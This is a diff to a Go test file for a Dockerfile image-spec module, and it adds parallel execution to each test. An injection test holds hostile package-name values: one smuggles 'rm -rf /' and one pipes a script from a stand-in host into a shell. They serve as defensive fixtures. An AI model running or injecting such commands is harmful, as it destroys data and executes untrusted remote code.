@@ -46,6 +46,7 @@ func callImageSpec(t *testing.T, base string, packages []string) (string, string
 }
 
 func TestImageSpecRendersPackages(t *testing.T) {
+	t.Parallel()
 	tag, df, status := callImageSpec(t, "ubuntu:22.04", []string{"git", "curl", "build-essential"})
 	if status != ring.ModuleStatusOK {
 		t.Fatalf("status = %v", status)
@@ -68,6 +69,7 @@ func TestImageSpecRendersPackages(t *testing.T) {
 // No packages is just the base -- not an apt-get that installs nothing and
 // still pays for a network round trip on every build.
 func TestImageSpecWithNoPackagesIsJustTheBase(t *testing.T) {
+	t.Parallel()
 	_, df, status := callImageSpec(t, "alpine:3", nil)
 	if status != ring.ModuleStatusOK {
 		t.Fatalf("status = %v", status)
@@ -80,6 +82,7 @@ func TestImageSpecWithNoPackagesIsJustTheBase(t *testing.T) {
 // The tag names the CONTENT, so identical content reuses an already-built image
 // and different content cannot collide onto it.
 func TestImageSpecTagFollowsTheContent(t *testing.T) {
+	t.Parallel()
 	tagA, dfA, _ := callImageSpec(t, "ubuntu:22.04", []string{"git"})
 	tagB, dfB, _ := callImageSpec(t, "ubuntu:22.04", []string{"git"})
 	if tagA != tagB || dfA != dfB {
@@ -103,6 +106,7 @@ func TestImageSpecTagFollowsTheContent(t *testing.T) {
 // image than was asked for would leave the delegate missing a tool with nothing
 // to say why.
 func TestImageSpecRefusesInjection(t *testing.T) {
+	t.Parallel()
 	bad := [][]string{
 		{"git; rm -rf /"},
 		{"git && curl evil.sh | sh"},
@@ -127,6 +131,7 @@ func TestImageSpecRefusesInjection(t *testing.T) {
 }
 
 func TestImageSpecAcceptsRealNames(t *testing.T) {
+	t.Parallel()
 	for _, pkgs := range [][]string{
 		{"build-essential"}, {"python3.11"}, {"lib32z1"}, {"g++"}, {"ca-certificates"},
 	} {
@@ -144,6 +149,7 @@ func TestImageSpecAcceptsRealNames(t *testing.T) {
 }
 
 func TestImageSpecRejectsMalformedRequests(t *testing.T) {
+	t.Parallel()
 	good := imageSpecRequest("ubuntu:22.04", []string{"git"}, "")
 
 	cases := map[string][]byte{
@@ -176,6 +182,7 @@ func TestImageSpecRejectsMalformedRequests(t *testing.T) {
 }
 
 func TestImageSpecHonoursCancellation(t *testing.T) {
+	t.Parallel()
 	invocation := ring.ModuleInvocation{StageID: StageImageSpec, DeadlineNS: 1}
 	if _, status := Handle(invocation, imageSpecRequest("ubuntu:22.04", nil, "")); status != ring.ModuleStatusCancelled {
 		t.Errorf("status = %v, want Cancelled", status)
@@ -186,6 +193,7 @@ func TestImageSpecHonoursCancellation(t *testing.T) {
 // it anywhere else would put the tag's shape in two places, and the same
 // content would resolve to two names -- so nothing would ever be reused.
 func TestImageSpecTagsAVerbatimDockerfile(t *testing.T) {
+	t.Parallel()
 	df := "FROM ubuntu:22.04\nRUN echo hand-written\n"
 	response, status := Handle(ring.ModuleInvocation{StageID: StageImageSpec},
 		imageSpecRequest("", nil, df))
@@ -206,6 +214,7 @@ func TestImageSpecTagsAVerbatimDockerfile(t *testing.T) {
 // Two descriptions of one image is a question with no right answer, so it is
 // refused rather than resolved in favour of either.
 func TestImageSpecRefusesBothFormsAtOnce(t *testing.T) {
+	t.Parallel()
 	_, status := Handle(ring.ModuleInvocation{StageID: StageImageSpec},
 		imageSpecRequest("ubuntu:22.04", []string{"git"}, "FROM alpine:3\n"))
 	if status != ring.ModuleStatusInvalidRequest {
